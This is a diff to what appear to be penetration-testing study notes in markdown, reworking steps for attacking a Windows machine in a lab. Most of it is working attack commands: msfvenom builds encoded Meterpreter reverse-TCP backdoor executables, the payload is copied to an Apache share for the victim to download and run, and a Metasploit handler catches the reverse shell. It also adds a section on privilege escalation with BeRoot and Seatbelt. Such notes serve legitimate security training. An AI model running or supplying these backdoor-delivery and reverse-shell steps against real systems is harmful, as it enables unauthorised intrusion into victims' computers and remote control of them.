@@ -63,9 +63,11 @@ run
 On Linux:
 ```bash
 # Generate payload
-msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 LPORT=444 -o /home/attacker/Desktop/Test.exe
+msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -f exe LHOST=10.10.1.13 \
+  LPORT=444 -o /home/attacker/Desktop/Test.exe
 
 # Start up Apache httpd for sharing "Test.exe" to Windows.
+cp /home/attacker/Desktop/Test.exe /var/www/html/share/ 
 
 # Enter Metasploit console:
 msfconsole
@@ -75,13 +77,9 @@ set payload windows/meterpreter/reverse_tcp
 set LHOST 10.10.1.13
 set LPORT 444
 exploit
-```
 
-On Windows:
-- Visit `http://10.10.1.13/share` and download/run `Test.exe` on Windows.
+# Visit `http://10.10.1.13/share` and download/run `Test.exe` on Windows.
 
-On Linux:
-```bash
 # If the Meterpreter shell is not automatically connected to the session:
 sessions -i 1
 
@@ -110,26 +108,35 @@ run vnc
 | `/usr/share/metasploit-framework/tools/exploit/nasm_shell.rb` | Convert assembly language into hex code. |
 | `msfvenom -p windows/shell_reverse_tcp LHOST=[Local IP Address] LPORT=[Listening Port] EXITFUNC=thread -f c -a x86 -b "\x00"` | Generate Windows shell code. |
 
-Hacking by the following tools:
-- https://github.com/AlessandroZ/BeRoot
-- https://github.com/GhostPack/Seatbelt
+## General step: Create reverse TCP backdoor
 
 ```bash
 # Create a malicious Windows executable file.
 msfvenom -p windows/meterpreter/reverse_tcp --platform windows -a x86 -e x86/shikata_ga_nai -b "\x00" \
-  LHOST=10.10.1.13 -f exe > /home/attacker/Desktop/Exploit.exe
+  LHOST=10.10.1.13 -f exe > /home/attacker/Desktop/<malicious file>
 
 # Run Metasploit
 msfconsole
 use exploit/multi/handler
 set payload windows/meterpreter/reverse_tcp
 set LHOST 10.10.1.13
+show options
 exploit -j -z
 
-# Start up Apache HTTPD and share/download/run "Exploit.exe" on Windows.
+# Start up Apache HTTPD and share/download/run <malicious file> on Windows.
+cp /home/attacker/Desktop/<malicious file> /var/www/html/share/ 
 
 # Back to Metasploit
 sessions -i 1
+```
+
+## Hacking by BeRoot and Seatbelt
+Hacking by the following tools:
+- https://github.com/AlessandroZ/BeRoot
+- https://github.com/GhostPack/Seatbelt
+
+```bash
+# Follow "General step: Create reverse TCP backdoor" and deploy malicious file called "Exploit.exe".
 
 # Check user ID
 getuid
